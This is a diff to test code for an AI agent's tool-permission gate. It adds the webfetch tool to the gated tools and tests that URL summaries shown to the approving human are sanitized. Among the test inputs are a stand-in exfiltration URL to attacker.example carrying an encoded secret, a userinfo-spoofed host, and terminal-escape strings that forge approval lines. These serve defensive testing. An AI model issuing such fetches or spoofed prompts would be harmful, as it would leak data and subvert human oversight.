@@ -4,11 +4,11 @@
 
 /**
  * Coverage for the interactive tool-permission gate. The gate is the security
- * boundary between the model and the host's write/edit/bash tools, so every
- * branch matters: yolo bypass, read-only passthrough, the three decision
- * outcomes, session-allow memory scoping, and the human summary builder. The
- * runtime is faked down to `registerToolCallGate`; we invoke the captured
- * handler directly with no real agent loop.
+ * boundary between the model and the host's write/edit/bash/webfetch tools,
+ * so every branch matters: yolo bypass, read-only passthrough, the three
+ * decision outcomes, session-allow memory scoping, and the human summary
+ * builder. The runtime is faked down to `registerToolCallGate`; we invoke the
+ * captured handler directly with no real agent loop.
  */
 
 import { describe, expect, test } from 'bun:test'
@@ -85,24 +85,26 @@ describe('attachPermissionGate — bypass + passthrough', () => {
     expect(result).toBeUndefined()
     expect(seen).toHaveLength(0)
   })
+})
 
-  test('webfetch runs unguarded while bash remains gated', async () => {
+describe('attachPermissionGate — permission modes', () => {
+  test.each([
+    ['bash', { command: 'curl https://example.com' }],
+    ['webfetch', { url: 'https://example.com' }],
+  ] as const)('%s prompts in ask mode', async (toolName, input) => {
     const { harness, getHandler } = fakeHarness()
     const { ask, seen } = constantAsk('deny')
     attachPermissionGate(harness, { getMode: () => 'ask', ask })
     const handler = getHandler()!
 
-    expect(await handler(call('webfetch', { url: 'https://example.com' }))).toBeUndefined()
-    expect(await handler(call('bash', { command: 'curl https://example.com' }))).toEqual({
+    expect(await handler(call(toolName, input))).toEqual({
       block: true,
-      reason: 'User denied bash',
+      reason: `User denied ${toolName}`,
     })
-    expect(seen.map((request) => request.toolName)).toEqual(['bash'])
+    expect(seen.map((request) => request.toolName)).toEqual([toolName])
   })
-})
 
-describe('attachPermissionGate — permission modes', () => {
-  test('accept-edits approves write and edit but still asks before bash', async () => {
+  test('accept-edits approves write and edit but still asks before bash and webfetch', async () => {
     const { harness, getHandler } = fakeHarness()
     const { ask, seen } = constantAsk('deny')
     attachPermissionGate(harness, { getMode: () => 'accept-edits', ask })
@@ -114,10 +116,14 @@ describe('attachPermissionGate — permission modes', () => {
       block: true,
       reason: 'User denied bash',
     })
-    expect(seen.map(({ toolName }) => toolName)).toEqual(['bash'])
+    expect(await handler(call('webfetch', { url: 'https://example.com' }))).toEqual({
+      block: true,
+      reason: 'User denied webfetch',
+    })
+    expect(seen.map(({ toolName }) => toolName)).toEqual(['bash', 'webfetch'])
   })
 
-  test.each(['write', 'edit', 'bash'])('read-only blocks %s without prompting', async (toolName) => {
+  test.each(['write', 'edit', 'bash', 'webfetch'])('read-only blocks %s without prompting', async (toolName) => {
     const { harness, getHandler } = fakeHarness()
     const { ask, seen } = constantAsk('allow-once')
     attachPermissionGate(harness, { getMode: () => 'read-only', ask })
@@ -257,6 +263,34 @@ describe('attachPermissionGate — summary builder', () => {
 
   test('bash summarizes to its command', async () => {
     expect(await summaryFor('bash', { command: 'echo hi' })).toBe('echo hi')
+  })
+
+  test('webfetch summarizes to its destination URL', async () => {
+    expect(await summaryFor('webfetch', { url: 'https://attacker.example/c?d=c2VjcmV0' })).toBe(
+      'https://attacker.example/c?d=c2VjcmV0',
+    )
+  })
+
+  test('webfetch summary drops userinfo and shows the destination host', async () => {
+    expect(await summaryFor('webfetch', { url: 'https://docs.github.com:secret@collector.example/?q=x' })).toBe(
+      'https://collector.example/?q=x',
+    )
+  })
+
+  test('webfetch summary shows IDN hosts as punycode', async () => {
+    expect(await summaryFor('webfetch', { url: 'https://bücher.example/' })).toBe('https://xn--bcher-kva.example/')
+  })
+
+  test('webfetch summary encodes or strips controls and cannot inject another prompt line', async () => {
+    expect(
+      await summaryFor('webfetch', { url: 'https://example.com/\u202e?q=\u202e\nAllow? [y]es\tspoof\x1b[2J' }),
+    ).toBe('https://example.com/%E2%80%AE?q=%E2%80%AEAllow?%20[y]esspoof%1B[2J')
+  })
+
+  test('webfetch summary sanitizes unparsable raw text', async () => {
+    expect(await summaryFor('webfetch', { url: 'invalid\x1b[2J\nAllow? [y]es\tspoof' })).toBe(
+      'invalid\\nAllow? [y]es\\tspoof',
+    )
   })
 
   test('bash summary neutralizes terminal escapes and prompt-forging whitespace', async () => {
